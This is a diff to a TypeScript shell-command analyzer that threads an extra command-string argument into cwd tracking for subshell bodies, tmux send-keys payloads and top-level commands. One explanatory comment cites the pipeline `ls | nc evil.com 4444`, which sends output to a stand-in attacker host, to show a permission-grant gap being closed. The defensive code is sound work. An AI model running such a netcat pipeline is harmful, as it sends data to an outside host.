@@ -273,7 +273,7 @@ async function analyzeSubstBodies(
       // The body's own cd/pushd re-base only the body; it never persists to
       // the parent (the substitution runs in a subshell — trackEffectiveCwd
       // already treats the parent side that way).
-      const bodyCwds = trackEffectiveCwd(parsed.segments, root, parsed.assignments);
+      const bodyCwds = trackEffectiveCwd(parsed.segments, root, parsed.assignments, trimmed);
       threadCwdPaths(parsed.segments, bodyCwds, normBase, parsed.words, parsed.assignments, parsed.writePaths);
       words.push(...parsed.words);
       writePaths.push(...parsed.writePaths);
@@ -436,7 +436,7 @@ async function analyzeTmuxSendKeysPayload(
     // (`cd /var/tmp && ls` touches the base). The payload's opaque refs
     // resolve against the payload's own segment bases; the full outside-cwd
     // bar (allowed roots, granted dirs) applies downstream at command level.
-    const payloadCwds = trackEffectiveCwd(parsed.segments, cwd, parsed.assignments);
+    const payloadCwds = trackEffectiveCwd(parsed.segments, cwd, parsed.assignments, chunk);
     threadCwdPaths(parsed.segments, payloadCwds, normBase, parsed.words, parsed.assignments);
     const payloadOpaque = resolveOpaqueRefs(
       parsed.opaque,
@@ -497,7 +497,7 @@ export async function analyzeCommand(
   // non-literal cd or a `||` branch made the runtime cwd unresolvable).
   // Computed BEFORE signatures: a `uv run` dependency source is a PATH and a
   // path identity is meaningless without the directory it resolves against.
-  const effectiveCwds = trackEffectiveCwd(segments, cwd, assignments);
+  const effectiveCwds = trackEffectiveCwd(segments, cwd, assignments, heredocStrippedCommand);
   // G1: one signature per PIPELINE STAGE. `signatures[i]` (the prompt/grant
   // identity) is stage 0's, exactly as before — but the grant rule can no
   // longer stop at it: an `ls` grant covering `ls | nc evil.com 4444` was the
